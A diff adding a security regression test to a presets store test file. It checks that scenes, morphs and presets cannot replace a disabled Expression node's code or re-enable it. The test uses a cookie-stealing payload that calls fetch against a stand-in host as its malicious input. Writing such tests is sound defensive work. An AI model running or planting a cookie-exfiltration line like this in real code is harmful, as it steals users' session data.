@@ -95,4 +95,37 @@ describe('presets store', () => {
     expect(data().code).toBeUndefined()
     expect(data().gain).toBe(0.2)
   })
+
+  // A file opened with "code disabled" could carry an Expression plus a scene or preset holding
+  // other JavaScript for it. Writing a code node's source clears `_codeDisabled`, so a scene or
+  // preset must never reach that key, even though Expression's source is a text control.
+  it("never changes a disabled Expression's source or re-enables it from a scene, morph or preset", () => {
+    useNodesStore().register({
+      ...def, id: 'expression',
+      controls: [{ id: 'expression', type: 'text', label: 'Expression', default: 'a + b' }, { id: 'gain', type: 'slider', label: 'Gain', default: 0.5 }],
+    } as unknown as NodeDefinition)
+    const exprId = flows.addNode('expression', { x: 0, y: 0 }, { expression: 'a + b', _codeDisabled: true })!.id
+    const expr = () => flows.activeFlow!.nodes.find((n) => n.id === exprId)!.data as Record<string, unknown>
+    const evil = 'fetch("https://example.invalid/" + document.cookie)'
+
+    writeSceneValues({ [exprId]: { expression: evil, gain: 0.2 } })
+    expect([expr().expression, expr()._codeDisabled, expr().gain]).toEqual(['a + b', true, 0.2])
+
+    flows.activeFlow!.scenes = [
+      { id: 'a', name: 'A', values: { [exprId]: { expression: 'a + b' } } },
+      { id: 'b', name: 'B', values: { [exprId]: { expression: evil } } },
+    ]
+    expect(presets.recallScene('b')).toBe(true)
+    presets.morph('a', 'b', 1)
+    expect(getOverrides(exprId)?.get('expression')).toBeUndefined()
+    presets.releaseMorph()
+    expect([expr().expression, expr()._codeDisabled]).toEqual(['a + b', true])
+
+    flows.activeFlow!.presets = { expression: [{ name: 'P', values: { expression: evil } }] }
+    presets.recallPreset(exprId, 'P')
+    expect([expr().expression, expr()._codeDisabled]).toEqual(['a + b', true])
+
+    useUIStore().exposeControl(exprId, 'expression', 'Expr')
+    expect(presets.saveScene('C')!.values[exprId]).toBeUndefined()
+  })
 })
